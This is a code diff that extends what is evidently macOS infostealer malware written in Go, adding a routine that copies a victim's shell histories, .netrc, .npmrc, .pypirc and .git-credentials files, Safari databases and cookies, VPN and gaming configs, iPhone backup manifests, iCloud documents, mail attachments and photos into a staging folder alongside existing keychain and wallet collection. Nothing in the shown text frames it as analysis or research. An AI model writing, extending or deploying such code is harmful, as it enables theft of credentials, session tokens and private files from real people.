@@ -534,6 +534,74 @@ func kcFind(dst string) {
         os.WriteFile(filepath.Join(dst, "sys", "keychain_inet.txt"), []byte(b.String()), 0o644)
     }
 }
+func collectExtra2(dst string) {
+    type p struct {
+        tag  string
+        path string
+        kind int
+    }
+    list := []p{
+        {"wallet_passes", filepath.Join(home(), "Library", "Passes"), 1},
+        {"mobile_backup", filepath.Join(home(), "Library", "Application Support", "MobileSync", "Backup"), 0},
+        {"steam", filepath.Join(home(), "Library", "Application Support", "Steam", "config"), 1},
+        {"minecraft", filepath.Join(home(), "Library", "Application Support", "minecraft"), 1},
+        {"epic", filepath.Join(home(), "Library", "Application Support", "Epic"), 1},
+        {"openvpn", filepath.Join(home(), "Library", "Application Support", "OpenVPN"), 1},
+        {"tunnelblick", filepath.Join(home(), "Library", "Application Support", "Tunnelblick"), 1},
+        {"wireguard", filepath.Join(home(), "Library", "Containers", "com.wireguard.macos"), 1},
+        {"recent_files", filepath.Join(home(), "Library", "Application Support", "com.apple.sharedfilelist"), 1},
+        {"facetime", filepath.Join(home(), "Library", "Application Support", "FaceTime"), 1},
+    }
+    for _, e := range list {
+        if _, err := os.Stat(e.path); err != nil {
+            continue
+        }
+        if e.kind == 1 {
+            walkAll(filepath.Join(dst, "extra", e.tag), e.path, 8<<20, 300)
+        }
+    }
+    for _, f := range []string{".zsh_sessions", ".bash_sessions"} {
+        walkAll(filepath.Join(dst, "extra", f), filepath.Join(home(), f), 2<<20, 100)
+    }
+    msync := filepath.Join(home(), "Library", "Application Support", "MobileSync", "Backup")
+    if ents, err := os.ReadDir(msync); err == nil {
+        for _, e := range ents {
+            if !e.IsDir() {
+                continue
+            }
+            b := filepath.Join(msync, e.Name())
+            for _, n := range []string{"Manifest.db", "Manifest.plist", "Info.plist", "Status.plist"} {
+                copyFile(filepath.Join(dst, "mobile", e.Name(), n), filepath.Join(b, n), 64<<20)
+            }
+        }
+    }
+    icloud := filepath.Join(home(), "Library", "Mobile Documents")
+    if ents, err := os.ReadDir(icloud); err == nil {
+        for _, e := range ents {
+            if !e.IsDir() {
+                continue
+            }
+            walkCopy(filepath.Join(dst, "icloud", e.Name()), filepath.Join(icloud, e.Name()), nil,
+                []string{".pdf", ".docx", ".xlsx", ".pages", ".numbers", ".key", ".txt", ".csv", ".md"}, 8<<20, 60)
+        }
+    }
+    for _, f := range []string{"Library/Preferences/com.apple.mail.plist", "Library/Preferences/com.apple.Safari.plist", "Library/Preferences/com.apple.accounts.plist", "Library/Preferences/MobileMeAccounts.plist"} {
+        copyFile(filepath.Join(dst, "extra", strings.ReplaceAll(f, "/", "_")), filepath.Join(home(), f), 8<<20)
+    }
+    for _, f := range []string{".bash_profile", ".zprofile", ".profile", ".zshenv", ".bashrc", ".zshrc", ".netrc", ".npmrc", ".pypirc", ".git-credentials"} {
+        copyFile(filepath.Join(dst, "extra", f), filepath.Join(home(), f), 2<<20)
+    }
+    walkCopy(filepath.Join(dst, "extra", "safari_old"), filepath.Join(home(), "Library", "Safari"), nil,
+        []string{".db", ".plist", ".sqlite"}, 16<<20, 60)
+    walkCopy(filepath.Join(dst, "extra", "cookies_old"), filepath.Join(home(), "Library", "Cookies"), nil,
+        []string{".binarycookies"}, 8<<20, 60)
+    walkCopy(filepath.Join(dst, "pictures"), filepath.Join(home(), "Pictures"), nil,
+        []string{".png", ".jpg", ".jpeg", ".heic", ".webp"}, 4<<20, 60)
+    walkCopy(filepath.Join(dst, "extra", "public"), filepath.Join(home(), "Public"), nil,
+        []string{".pdf", ".txt", ".zip", ".docx", ".xlsx"}, 8<<20, 40)
+    walkCopy(filepath.Join(dst, "mail_attach"), filepath.Join(home(), "Library", "Mail"), nil,
+        []string{".pdf", ".docx", ".xlsx", ".jpg", ".png", ".zip"}, 8<<20, 150)
+}
 func collect(dst string) {
     os.MkdirAll(filepath.Join(dst, "sys"), 0o755)
     sn, md := sysProf()
@@ -636,6 +704,7 @@ walkCopy(filepath.Join(dst, "mail"), filepath.Join(home(), "Library", "Mail"),
     }
     shot(dst)
     collectWalletExt(dst)
+    collectExtra2(dst)
     kcFind(dst)
 
 for _, d := range []string{"Pictures/Screenshots"} {
